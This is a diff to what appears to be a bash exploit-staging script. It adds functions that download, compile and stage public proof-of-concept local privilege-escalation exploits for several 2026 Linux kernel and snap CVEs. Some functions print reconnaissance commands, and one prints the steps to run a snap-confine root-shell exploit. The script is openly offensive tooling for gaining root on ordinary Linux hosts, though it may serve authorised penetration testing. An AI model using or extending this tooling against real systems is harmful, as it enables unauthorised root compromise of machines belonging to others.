@@ -750,3 +750,106 @@ perform_cve_2015_1328() {
     generate_exploit_download
 
 }
+
+#copy fail
+perform_copy_fail() {
+    perform_cve_2026_31431
+}
+
+perform_cve_2026_31431() {
+    local url="https://raw.githubusercontent.com/theori-io/copy-fail-CVE-2026-31431/refs/heads/main/copy_fail_exp.py"
+    local cve_dir="CVE-2026-31431"
+    if [[ ! -d "$cve_dir" ]]; then
+        mkdir -p "$cve_dir"
+        wget "$url" -P "$cve_dir"
+    fi
+    echo 'lsmod | grep algif_aead'
+    echo 'grep -i algif_aead /lib/modules/$(uname -r)/modules.builtin'
+    echo 'grep -rn "algif_aead" /etc/modprobe.d/ /lib/modprobe.d/'
+    generate_linux_download "$cve_dir/copy_fail_exp.py" "copy_fail_exp.py"
+}
+
+perform_cve_2026_43500() {
+    local url="https://raw.githubusercontent.com/nu11secur1ty/CVE-mitre/refs/heads/main/2026/CVE-2026-43284-CVE-2026-43500/kukurigu.py"
+    local cve_dir="CVE-2026-43500"
+    if [[ ! -d "$cve_dir" ]]; then
+        mkdir -p "$cve_dir"
+        wget "$url" -P "$cve_dir"
+    fi
+    echo 'lsmod | grep -E "esp4|esp6|rxrpc"'
+    echo 'cat /proc/sys/kernel/unprivileged_userns_clone'
+    echo 'grep CONFIG_ESPINTCP /boot/config-$(uname -r)'
+    generate_linux_download "$cve_dir/kukurigu.py" "kukurigu.py"
+}
+
+perform_cve_2026_43503() {
+    local url="https://raw.githubusercontent.com/ProjectZeroDays/cve-2026-43503/refs/heads/main/dirtyclone.py"
+    local cve_dir="CVE-2026-43503"
+    if [[ ! -d "$cve_dir" ]]; then
+        mkdir -p "$cve_dir"
+        wget "$url" -P "$cve_dir"
+    fi
+    generate_linux_download "$cve_dir/dirtyclone.py" "dirtyclone.py"
+
+}
+
+perform_cve_2026_3888() {
+    echo "snap version"
+    echo "snap list"
+    echo "systemctl list-timers | grep tmpfiles"
+    local url="https://github.com/TheCyberGeek/CVE-2026-3888-snap-confine-systemd-tmpfiles-LPE/archive/refs/heads/main.zip"
+    local cve_dir="CVE-2026-3888"
+    download_git_mainzip "$url" "$cve_dir"
+    pushd "$cve_dir" || return 1
+    if [[ ! -z $target_snapcore ]]; then
+        echo "Target snap core: $target_snapcore"
+        sed -E -i "s/core22/$target_snapcore/g" exploit_suid.c
+    fi
+    if [[ -f "${cve_dir}.done" ]]; then
+        echo "Exploit already compiled."
+    else
+        echo "Compiling exploit..."
+        echo "all:" > Makefile
+        echo -e "\tgcc -O2 -static -o exploit exploit_suid.c" >> Makefile
+        echo -e "\tgcc -nostdlib -static -Wl,--entry=_start -o librootshell.so librootshell_suid.c" >> Makefile
+        if [[ -z $target_os ]]; then
+            local target_os="ubuntu:24.04"
+        fi
+        compile_cpp
+        touch "${cve_dir}.done"
+    fi  
+    popd || return 1
+    generate_exploit_download
+    echo 'echo $XDG_RUNTIME_DIR'
+    echo 'export XDG_RUNTIME_DIR=/run/user/$(id -u)'
+    echo 'export DBUS_SESSION_BUS_ADDRESS=unix:path=$XDG_RUNTIME_DIR/bus'
+    echo './exploit ./librootshell.so'
+    echo 'Reset the snap if stale'
+    echo 'systemd-run --user --scope --unit=snap.reset$(date +%s) -- /bin/bash -c "env -i SNAP_INSTANCE_NAME=firefox /usr/lib/snapd/snap-confine --base snapd snap.firefox.hook.configure /nonexistent; exit"'
+    
+}
+
+perform_cve_2026_46331() {
+    local url="https://github.com/sgkdev/packet_edit_meme/archive/refs/heads/main.zip"
+    local cve_dir="CVE-2026-46331"
+    download_git_mainzip "$url" "$cve_dir"
+    pushd "$cve_dir" || return 1
+    if [[ -f "${cve_dir}.done" ]]; then
+        echo "Exploit already compiled."
+    else
+        compile_cpp
+        touch "${cve_dir}.done"
+    fi  
+    popd || return 1
+    generate_exploit_download
+}
+
+perform_cve_2026_74469() {
+    local url="https://raw.githubusercontent.com/manizada/DiagSpill/refs/heads/main/diagspill_root_repro.py"
+    local cve_dir="CVE-2026-74469"
+    if [[ ! -d "$cve_dir" ]]; then
+        mkdir -p "$cve_dir"
+        wget "$url" -P "$cve_dir"
+    fi
+    generate_linux_download "$cve_dir/diagspill_root_repro.py" "diagspill_root_repro.py"
+}
